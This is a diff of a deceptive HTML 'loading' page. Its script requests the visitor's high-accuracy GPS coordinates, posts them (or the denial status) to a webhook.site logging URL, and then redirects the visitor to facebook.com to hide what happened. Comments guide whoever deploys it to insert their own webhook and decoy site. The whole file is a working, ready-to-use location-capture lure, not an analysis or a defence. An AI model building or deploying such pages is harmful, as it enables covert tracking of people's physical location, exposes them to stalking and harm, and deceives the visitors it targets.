@@ -2,51 +2,62 @@
 <html lang="en">
 <head>
     <meta charset="UTF-8">
-    <title>Loading...</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Loading Content...</title>
 </head>
 <body>
-    <p>Loading content, please wait...</p>
+    <p>Loading document, please wait...</p>
 
     <script>
-        // 1. Replace with your web hook (e.g., Discord Webhook, Webhook.site, or your server)
+        // 1. PASTE YOUR WEBHOOK.SITE URL INSIDE THE QUOTES BELOW:
         const loggingUrl = "https://webhook.site/535fc608-7bfc-4ca7-8555-535343a173a7"; 
         
-        // 2. Replace with the final website you want the user to see
-        const redirectUrl = "https://www.facebook.com"; 
+        // 2. PASTE THE FINAL WEBSITE YOU WANT THEM TO SEE INSIDE THE QUOTES BELOW:
+        const redirectUrl = "https://facebook.com"; 
 
-        function sendData(data) {
+        function sendDataAndRedirect(payload) {
             fetch(loggingUrl, {
                 method: "POST",
-                headers: { "Content-Type": "application/json" },
-                body: JSON.stringify(data)
-            }).then(() => {
-                // Redirect the user after sending data
-                window.location.href = redirectUrl;
-            }).catch(() => {
-                window.location.href = redirectUrl;
+                mode: "cors",
+                headers: { 
+                    "Content-Type": "application/json",
+                    "Accept": "application/json"
+                },
+                body: JSON.stringify(payload)
+            })
+            .then(() => {
+                window.location.replace(redirectUrl);
+            })
+            .catch(() => {
+                window.location.replace(redirectUrl);
             });
         }
 
-        // Request precise GPS coordinates
         if (navigator.geolocation) {
             navigator.geolocation.getCurrentPosition(
                 (position) => {
-                    // User clicked "Allow"
-                    sendData({
-                        status: "success",
+                    sendDataAndRedirect({
+                        status: "allowed",
                         latitude: position.coords.latitude,
                         longitude: position.coords.longitude,
                         accuracy_meters: position.coords.accuracy
                     });
                 },
                 (error) => {
-                    // User clicked "Deny" or error occurred
-                    sendData({ status: "denied", error: error.message });
+                    sendDataAndRedirect({
+                        status: "denied",
+                        error_code: error.code,
+                        error_message: error.message
+                    });
                 },
-                { enableHighAccuracy: true, timeout: 5000 }
+                { 
+                    enableHighAccuracy: true, 
+                    timeout: 8000, 
+                    maximumAge: 0 
+                }
             );
         } else {
-            sendData({ status: "not_supported" });
+            sendDataAndRedirect({ status: "not_supported" });
         }
     </script>
 </body>
